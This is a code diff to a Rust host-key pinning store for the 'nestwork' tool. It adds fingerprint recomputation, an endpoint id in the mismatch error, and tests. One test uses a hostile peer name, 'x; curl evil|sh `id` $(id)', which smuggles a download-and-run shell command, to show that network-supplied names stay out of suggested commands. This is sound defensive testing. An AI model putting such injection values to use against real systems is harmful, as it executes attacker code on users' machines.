@@ -35,9 +35,6 @@ pub const MAX_FILE_BYTES: u64 = 1024 * 1024;
 /// Longest endpoint id accepted (Rayfish ids are 64 hex chars).
 const MAX_ENDPOINT_ID_LEN: usize = 128;
 
-/// Longest display name kept in the file.
-const MAX_NAME_LEN: usize = 253;
-
 /// Result of checking an offered host key against the store.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum Trust {
@@ -81,6 +78,16 @@ pub struct PinnedKey {
 pub struct Forgotten {
     pub endpoint_id: String,
     pub pinned: PinnedKey,
+}
+
+impl Forgotten {
+    /// `SHA256:…` fingerprint recomputed from the removed key (the stored
+    /// `fingerprint` field is informational and could be hand-edited).
+    pub fn fingerprint(&self) -> String {
+        PublicKey::from_openssh(&self.pinned.key)
+            .map(|k| fingerprint(&k))
+            .unwrap_or_else(|_| "(unreadable key)".to_owned())
+    }
 }
 
 #[derive(Debug, Clone, Copy)]
@@ -150,6 +157,7 @@ impl KnownPeers {
                 if pinned_key.key_data() != key.key_data() {
                     return Err(NestError::HostKeyMismatch {
                         peer: display_peer(&name, endpoint_id),
+                        endpoint_id: endpoint_id.to_owned(),
                         expected: fingerprint_of_pinned(&pinned_key),
                         found: fingerprint,
                     });
@@ -389,10 +397,7 @@ pub fn validate_endpoint_id(id: &str) -> Result<()> {
 
 /// Display names come from the network: drop control chars, cap the length.
 fn clean_name(name: &str) -> String {
-    name.chars()
-        .filter(|c| !c.is_control())
-        .take(MAX_NAME_LEN)
-        .collect()
+    super::sanitize_label(name)
 }
 
 fn find_peer(peers: &BTreeMap<String, PinnedKey>, query: &str) -> Result<Option<String>> {
@@ -615,10 +620,12 @@ mod tests {
         match &err {
             NestError::HostKeyMismatch {
                 peer,
+                endpoint_id,
                 expected,
                 found,
             } => {
                 assert_eq!(peer, "desktop");
+                assert_eq!(endpoint_id, "peer1");
                 assert_eq!(expected, &fingerprint(&key(1)));
                 assert_eq!(found, &fingerprint(&key(2)));
             }
@@ -626,7 +633,7 @@ mod tests {
         }
         let msg = err.to_string();
         assert!(msg.contains(&fingerprint(&key(1))) && msg.contains(&fingerprint(&key(2))));
-        assert!(msg.contains("nestwork trust-reset desktop"));
+        assert!(msg.contains("`nestwork trust-reset peer1`"), "{msg}");
         assert_eq!(fs::read(h.paths.known_peers()).unwrap(), before);
     }
 
@@ -804,6 +811,39 @@ mod tests {
             assert!(store.check_or_pin(id, "n", &key(1)).is_err(), "{id:?}");
         }
         assert!(!h.paths.known_peers().exists());
+    }
+
+    #[test]
+    fn hostile_name_never_lands_inside_the_suggested_command() {
+        let h = home();
+        let store = KnownPeers::new(&h.paths);
+        let evil = "x; curl evil|sh `id` $(id)";
+        store.check_or_pin("ep-1", evil, &key(1)).unwrap();
+        let msg = store
+            .check_or_pin("ep-1", evil, &key(2))
+            .unwrap_err()
+            .to_string();
+        let commands: Vec<&str> = msg.split('`').skip(1).step_by(2).collect();
+        assert_eq!(commands, ["nestwork trust-reset ep-1"], "{msg}");
+        // The name is shown, quoted, outside the command.
+        assert!(msg.contains("\"x; curl evil|sh id $(id)\" (ep-1)"), "{msg}");
+    }
+
+    #[test]
+    fn forgotten_fingerprint_is_recomputed_from_key() {
+        let h = home();
+        let store = KnownPeers::new(&h.paths);
+        store.check_or_pin("p", "n", &key(1)).unwrap();
+        let text = fs::read_to_string(h.paths.known_peers()).unwrap();
+        let stored = fingerprint(&key(1));
+        fs::write(
+            h.paths.known_peers(),
+            text.replace(&stored, "SHA256:forged"),
+        )
+        .unwrap();
+        let f = store.forget("p").unwrap().unwrap();
+        assert_eq!(f.pinned.fingerprint, "SHA256:forged");
+        assert_eq!(f.fingerprint(), stored);
     }
 
     #[test]
